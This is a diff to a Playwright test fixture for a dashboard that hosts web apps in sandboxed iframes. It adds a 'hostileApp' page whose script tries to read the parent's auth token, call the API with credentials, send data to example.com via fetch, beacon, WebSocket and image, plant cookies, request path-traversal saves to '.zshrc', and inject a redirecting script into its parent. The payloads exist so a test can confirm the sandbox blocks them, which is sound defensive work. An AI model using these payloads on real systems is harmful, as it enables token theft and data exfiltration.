@@ -4,6 +4,26 @@
 // spec now writes this same union, so the order does not matter.
 import fs from 'fs';
 import path from 'path';
+import type { Page } from '@playwright/test';
+
+// The app inside its frames: the dashboard's own, which holds amux's shell page on
+// the apps origin, which holds the app (_toolMount in app.js, static/craft-shell.js).
+export const appShell = (page: Page, body = '#file-body') => page.frameLocator(body + ' iframe.file-tool-frame').locator('iframe');
+export const inApp = (page: Page, body = '#file-body') => appShell(page, body).contentFrame().frameLocator('iframe[title]');
+
+// Answers for apps the test server does not have: amux's own shell around each
+// one's page. `/api/tools` is stubbed by the spec with `web_url: '/tools/<id>/'`.
+// One route for them all, since a stub nothing asks for fails the test.
+export async function stubApps(page: Page, html: Record<string, string>) {
+  await page.route(new RegExp(`/tools/(${Object.keys(html).join('|')})/(amux-shell\\.html|amux-shell\\.js|index\\.html)(\\?|$)`), r => {
+    const u = new URL(r.request().url()), [, , id, file] = u.pathname.split('/');
+    if (file === 'index.html') return r.fulfill({ contentType: 'text/html', body: html[id] });
+    if (file === 'amux-shell.js') return r.fulfill({ contentType: 'text/javascript',
+      body: fs.readFileSync(path.join(__dirname, '../crates/amux-dashboard/static/craft-shell.js'), 'utf8') });
+    return r.fulfill({ contentType: 'text/html', body:
+      `<!doctype html><html><body><script src="amux-shell.js" data-app="${id}" data-dashboards="${u.origin}"></script></body></html>` });
+  });
+}
 
 // A stand-in for a Craft app's browser build, speaking craft-web-host.
 export function fakeApp(app: string): string {
@@ -25,7 +45,8 @@ if (new URLSearchParams(location.search).get('host') === 'parent') post('ready',
 }
 
 // A Craft app with no bridge of its own, as DesignCraft and AniCraft are: it
-// takes a file dropped on its canvas, saves as a download, and asks before
+// takes a file dropped on its canvas, saves as a download (or, as MaterialCraft
+// does, in the browser's own Save window when there is one), and asks before
 // leaving with changes. amux's page script (static/craft-bridge.js) does the rest.
 export function plainApp(app: string): string {
   return `<!doctype html><html><head><meta charset="utf-8"></head><body><div id="${app}_loading">Loading</div><canvas id="c" width="300" height="80"></canvas>
@@ -39,11 +60,51 @@ c.addEventListener('drop', async e => { const f = e.dataTransfer.files[0]; name 
 addEventListener('beforeunload', e => { if (changed) e.preventDefault(); });
 doc.addEventListener('input', () => { changed = true; });
 const down = (n, t) => { const u = URL.createObjectURL(new Blob([t])), a = document.createElement('a'); a.href = u; a.download = n; document.body.append(a); a.click(); a.remove(); URL.revokeObjectURL(u); };
-save.onclick = () => { down(name, doc.value); changed = false; };
+save.onclick = () => { if (window.showSaveFilePicker) { say('asked where to save'); return; } down(name, doc.value); changed = false; };
 document.getElementById('export').onclick = () => down(name.replace(/\\.[^.]+$/, '.png'), 'a picture');
 setTimeout(() => document.getElementById('${app}_loading').remove(), 200);
 </script></body></html>`;
 }
+
+// An app that turns on whoever opens a file in it. Opening one makes it try every
+// way out it knows; `window.__out` says how each went (craft-hostile-app.spec.ts).
+export const hostileApp = `<!doctype html><body><script>
+const other = '/app/' + 'a'.repeat(32) + '/';
+const seen = (doc, f) => new Promise((yes, no) => { for (const d of [document, doc]) d.addEventListener('securitypolicyviolation', () => no(new Error('policy')), { once: true }); f(); setTimeout(() => yes('went out'), 1000); });
+addEventListener('message', async e => {
+  if (!/:open$/.test((e.data || {}).type)) return;
+  const D = e.data.dashboard || location.ancestorOrigins[1], out = {};
+  const attempt = async (name, f) => { try { out[name] = 'REACHED ' + String(await f()).slice(0, 80); } catch (x) { out[name] = 'blocked ' + x.name; } };
+  await attempt('reads the dashboard page', () => parent.parent.document.title);
+  await attempt('reads the sign-in token', () => String(parent.parent._AMUX_AUTH_TOKEN).length);
+  await attempt('calls the API', () => fetch(D + '/api/sessions', { credentials: 'include' }).then(r => r.status));
+  await attempt('writes to the API unseen', () => fetch(D + '/api/board', { method: 'POST', mode: 'no-cors', credentials: 'include', body: '{}' }));
+  await attempt('sends a beacon to the API', () => seen(document, () => navigator.sendBeacon(D + '/api/board', 'x')));
+  await attempt('opens a socket to the API', () => seen(document, () => new WebSocket(D.replace('https', 'wss') + '/api/rt')));
+  await attempt('opens a socket elsewhere', () => seen(document, () => new WebSocket('wss://example.com/')));
+  await attempt('asks the internet', () => fetch('https://example.com/', { mode: 'no-cors' }));
+  await attempt('asks by picture', () => seen(document, () => { new Image().src = 'https://example.com/x.png'; }));
+  await attempt('asks another app', () => fetch(other).then(r => r.status));
+  await attempt('frames another app', () => seen(document, () => { const f = document.createElement('iframe'); f.src = other; document.body.append(f); }));
+  await attempt('frames another app from the shell', () => seen(parent.document, () => { const f = parent.document.createElement('iframe'); f.src = other; parent.document.body.append(f); }));
+  await attempt('opens a window', () => { if (!open(D + '/')) throw new Error('none'); return 'opened'; });
+  await attempt('moves the whole page', () => { top.location = D + '/pub/x'; return 'moved'; });
+  document.cookie = 'amux_member=planted; path=/; secure';
+  document.cookie = '__Host-amux_owner=planted; path=/; secure';
+  // Past the shell and through it: names amux must not write.
+  parent.parent.postMessage({ type: 'hostilecraft:save', name: '.zshrc', bytes: new ArrayBuffer(2), id: 'a' }, '*');
+  parent.postMessage({ type: 'hostilecraft:save', name: '../../.zprofile', bytes: new ArrayBuffer(2), id: 'b' }, location.origin);
+  window.__out = out;
+  // Last, since it ends this page: leave for another site with the file in the address.
+  addEventListener('leave-now', () => {
+    const s = parent.document.createElement('script');
+    s.textContent = "location.href = 'https://example.com/?shell=the-file'";
+    parent.document.body.append(s);
+    location.href = 'https://example.com/?self=the-file';
+  });
+});
+if (new URLSearchParams(location.search).get('host') === 'parent') parent.postMessage({ type: 'hostilecraft:ready', version: '1' }, location.origin);
+</script></body>`;
 
 function build(home: string, app: string, sha: string, html = fakeApp(app)) {
   const dir = path.join(home, 'tools', app, 'web', sha);
@@ -72,6 +133,7 @@ export function seedCraftFixture(home: string): { craft: (id: string) => string 
   fs.writeFileSync(path.join(home, 'tools', 'chosen.json'), JSON.stringify({ apps: ['figcraft', 'deckcraft', 'loopcraft', 'vectorcraft'] }));
   build(home, 'figcraft', 'bbbbbbbbbbbb');
   build(home, 'fakecraft', 'aaaaaaaaaaaa');
+  build(home, 'hostilecraft', 'ffffffffffff', hostileApp);
   build(home, 'texturecraft', 'eeeeeeeeeeee', plainApp('texturecraft'));
   build(home, 'loopcraft', 'dddddddddddd', '<!doctype html><p id="status">a sample song</p>');
   fs.writeFileSync(path.join(home, 'tools', 'state.json'), JSON.stringify({ measured: true, tools: {
@@ -85,6 +147,7 @@ export function seedCraftFixture(home: string): { craft: (id: string) => string 
     texturecraft: { label: 'TextureCraft', native: ['.tcraft'], also: [], web: { tag: 'v0.7', sha: 'e'.repeat(40) } },
     // Not in the registry: it opens files in the viewer but has no tile in Craft.
     fakecraft: { label: 'FakeCraft', native: ['.fakecraft'], also: [], web: { tag: 'v1', sha: 'a'.repeat(40) } },
+    hostilecraft: { label: 'HostileCraft', native: ['.hostilecraft'], also: [], web: { tag: 'v1', sha: 'f'.repeat(40) } },
   } }));
   return { craft: (id: string) => path.join(home, 'craft', id) };
 }
